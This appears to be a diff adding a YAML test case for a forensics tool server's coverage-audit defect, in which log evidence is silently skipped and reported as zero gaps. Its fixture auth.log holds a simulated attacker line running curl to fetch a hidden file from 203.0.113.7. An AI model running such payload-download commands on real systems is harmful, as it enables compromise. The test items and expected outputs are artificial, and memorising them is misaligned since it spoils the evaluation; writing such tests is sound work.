@@ -1,0 +1,55 @@
+# Matrix case P1030-007: audit_tool_coverage skips every classified item
+# whose artifact_type has no entry in _EVIDENCE_TOOL_MAP (review.py:216-219)
+# and says nothing about it. log_file and log_directory (and also
+# browser_history, autoruns_csv, yara_rules) have no entry, so a case that
+# holds only Linux logs answers evidence_items 0 and total_gaps 0 before any
+# tool has been run, the same answer as a case where every applicable tool
+# was run.
+case_id: P1030-007
+problem: P1030
+server: mulder
+variant: mulder-3164843
+commit: 3164843baf74c7fe69e7121dbd6150f8f77ce660
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "리눅스 서버의 로그만 받아 조사하는 사건은 흔하고, 마감 전 `audit_tool_coverage`로 빠진 분석을 확인하는 것은 도구 설명이 시키는 일이다."
+coverage: "partial: log_file and log_directory are shown; browser_history, autoruns_csv and yara_rules are left out of the map the same way"
+coverage_ko: "`log_file`과 `log_directory`만 보였다. `browser_history`, `autoruns_csv`, `yara_rules`도 같은 방식으로 맵에서 빠진다."
+summary: >-
+  scan_evidence classifies an auth.log file and a web server logs/ folder (2
+  items); right after it, with no analysis tool run, audit_tool_coverage
+  returns success with evidence_items 0 and total_gaps 0, and no word that
+  both items were left out of the check.
+summary_ko: "`scan_evidence`는 `auth.log` 파일과 웹 서버 `logs/` 폴더를 증거 2개로 분류한다. 아무 분석 도구도 돌리지 않은 바로 뒤 `audit_tool_coverage`는 success에 `evidence_items: 0`, `total_gaps: 0`을 돌려주고, 두 항목을 점검에서 뺐다는 말이 없다."
+defect_ko: "이 서버는 도구 맵에 없는 증거 유형을 표시 없이 점검에서 뺀다. 점검하지 못한 증거는 그 수와 유형을 응답에 알려야 한다. 모델은 `total_gaps: 0`을 보고 빠진 분석이 없다고 알고, 로그를 하나도 분석하지 않은 채 마감으로 넘어간다."
+setup_ko: "리눅스 서버에서 받은 `auth.log`와 nginx `logs/` 폴더만 증거 폴더에 둔다."
+fixture:
+  - path: auth.log
+    text: |
+      Nov 20 03:12:40 web01 sshd[2209]: Failed password for invalid user admin from 198.51.100.23 port 51790 ssh2
+      Nov 20 03:12:44 web01 sshd[2211]: Accepted password for deploy from 198.51.100.23 port 51822 ssh2
+      Nov 20 03:12:44 web01 sshd[2211]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+      Nov 20 03:14:02 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -o /tmp/.x http://203.0.113.7/x
+  - path: logs/access.log
+    text: |
+      198.51.100.23 - - [20/Nov/2026:03:10:11 +0000] "GET /wp-login.php HTTP/1.1" 200 4512 "-" "Mozilla/5.0"
+      198.51.100.23 - - [20/Nov/2026:03:10:12 +0000] "POST /wp-login.php HTTP/1.1" 302 0 "-" "Mozilla/5.0"
+steps:
+  - tool: scan_evidence
+    note_ko: "준비: 사건 만들기"
+    args:
+      evidence_path: ${EVIDENCE}
+      case_id: web01-2026-11
+  - tool: audit_tool_coverage
+    note_ko: "결함 호출: 아무 도구도 돌리지 않은 상태에서 남은 도구 점검"
+expect:
+  - step: 1
+    note_ko: "증거 2개가 `log_file`과 `log_directory`로 분류된다"
+    regex: '"type_summary": \{\s*"log_file": 1,\s*"log_directory": 1\s*\},\s*"total_items": 2'
+  - step: 2
+    note_ko: "점검은 증거 0개, 빈 곳 0개로 success를 돌려준다"
+    regex: '"status": "success",\s*"evidence_items": 0,\s*"total_gaps": 0,\s*"coverage": \[\]'
+  - step: 2
+    note_ko: "점검에서 뺀 항목이나 유형을 알리는 말이 없다"
+    not_regex: '(?i)unsupported|not covered|excluded|log_file|log_directory'
